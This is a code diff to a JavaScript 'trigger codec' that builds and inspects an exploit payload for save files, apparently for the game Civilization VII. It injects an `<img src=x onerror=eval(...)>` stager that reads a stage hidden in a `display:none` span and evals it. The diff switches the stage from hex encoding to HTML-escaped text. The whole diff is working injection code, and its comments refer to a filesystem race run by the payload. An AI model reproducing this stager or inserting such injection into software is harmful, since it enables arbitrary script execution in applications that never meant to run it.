@@ -1,28 +1,28 @@
 /* SPDX-License-Identifier: MIT; copyright (c) 2026 Gezine. */
 /* CIV7 trigger codec. No filesystem or native calls in this factory. */
 window.__cfsSaveCodec = (function () {
-    var stager =
-        "<img src=x onerror=\"eval(document.body.textContent.match(/XSSP:[0-9]+:[0-9a-f]+/g).map(x=>x.split(':')[2]).join('').replace(/../g,x=>String.fromCharCode(parseInt(x,16))))\">";
-    // Diagnostic only: preserve the same direct eval and hex decoder, with
-    // timestamps before the DOM read and after each transformation.
-    var timedStager =
-        '<img src=x onerror="' +
-        "window.__cfsTriggerTiming=[['onerror',Date.now()]];" +
-        'var __cfsText=document.body.textContent;' +
-        "window.__cfsTriggerTiming.push(['body-read',Date.now()]);" +
-        "var __cfsHex=__cfsText.match(/XSSP:[0-9]+:[0-9a-f]+/g).map(x=>x.split(':')[2]).join('');" +
-        "window.__cfsTriggerTiming.push(['hex-found',Date.now()]);" +
-        'var __cfsCode=__cfsHex.replace(/../g,x=>String.fromCharCode(parseInt(x,16)));' +
-        "window.__cfsTriggerTiming.push(['hex-decoded',Date.now()]);" +
-        'eval(__cfsCode)">';
+    // The stage travels as HTML-escaped text in the hidden span. The HTML parser
+    // decodes it back before eval; only '&' and '<' need escaping in a text node.
+    function rawStager(length, timings) {
+        var open = '<img src=x onerror="';
+        if (timings) {
+            return open +
+                "window.__cfsTriggerTiming=[['onerror',Date.now()]];" +
+                "var __cfsText=document.body.textContent;" +
+                "window.__cfsTriggerTiming.push(['body-read',Date.now()]);" +
+                "var __cfsStage=__cfsText.substr(__cfsText.indexOf('XSSP:0:')+7," + length + ");" +
+                "window.__cfsTriggerTiming.push(['stage-found',Date.now()]);" +
+                'eval(__cfsStage)">';
+        }
+        return open +
+            "var t=document.body.textContent;" +
+            "eval(t.substr(t.indexOf('XSSP:0:')+7," + length + "))\">";
+    }
+    function escapeHtmlText(value) {
+        return value.replace(/&/g, '&amp;').replace(/</g, '&lt;');
+    }
     var hiddenStart = '<span style="display:none">';
     var hiddenEnd = '</span>';
-    // Fixed-size timing record segment appended after the stage hex
-    // (installed zeroed = no record). The runtime payload reads it before the
-    // FS race and patches the hex in place after a successful run.
-    // The stager only collects XSSP segments, so this is inert at boot.
-    // From yyoossk/CivSwitchFS (51b7453).
-    var slotSegment = ' XCFG:1:' + new Array(121).join('0');
     var maximum = 4 * 1024 * 1024;
 
     function ascii(text) {
@@ -93,18 +93,18 @@ window.__cfsSaveCodec = (function () {
     function inspect(bytes) {
         var record = scan(bytes);
         var value = record.value;
-        var prefix = value.indexOf(timedStager) === 0 ? timedStager : stager;
+        var prefixMatch = /^<img src=x onerror="[^"]*">/.exec(value);
+        if (!prefixMatch) throw new Error('Existing trigger unrecognized');
+        var prefix = prefixMatch[0];
         var hidden = value.indexOf(prefix + hiddenStart + 'XSSP:0:') === 0;
         var start = prefix + (hidden ? hiddenStart : '') + 'XSSP:0:';
         var end = hidden ? hiddenEnd : '';
-        var hex = value.slice(start.length, value.length - end.length);
-        var slotMatch = / XCFG:1:[0-9a-f]{120}$/.exec(hex);
-        if (slotMatch) hex = hex.slice(0, hex.length - slotMatch[0].length);
+        var payload = value.slice(start.length, value.length - end.length);
         if (
             value.indexOf(start) !== 0 ||
             (end && value.slice(-end.length) !== end) ||
-            !/^[0-9a-f]+$/.test(hex) ||
-            hex.length % 2
+            !payload.length ||
+            !/^(?:[^<&]|&amp;|&lt;)+$/.test(payload)
         )
             throw new Error('Existing trigger unrecognized');
         return record;
@@ -123,17 +123,15 @@ window.__cfsSaveCodec = (function () {
         } catch (ignored) {
             record = inspectTemplate(bytes);
         }
-        var code = ascii(stage),
-            hex = [];
-        if (!code.length) throw new Error('Empty image');
-        for (var i = 0; i < code.length; i++)
-            hex.push(('0' + code[i].toString(16)).slice(-2));
+        if (typeof stage !== 'string' || !stage.length)
+            throw new Error('Empty image');
+        if (/[^\x00-\x7f]/.test(stage) || /[\0\r]/.test(stage))
+            throw new Error('Unsupported image character');
         var value = ascii(
-            (timings ? timedStager : stager) +
+            rawStager(stage.length, timings) +
                 (hideText ? hiddenStart : '') +
                 'XSSP:0:' +
-                hex.join('') +
-                slotSegment +
+                escapeHtmlText(stage) +
                 (hideText ? hiddenEnd : '')
         );
         var size =
@@ -271,7 +269,6 @@ window.__cfsSaveCodec = (function () {
         replace: replace,
         sha256: sha256,
         sha256Async: sha256Async,
-        stager: stager,
         maximum: maximum
     };
 })();
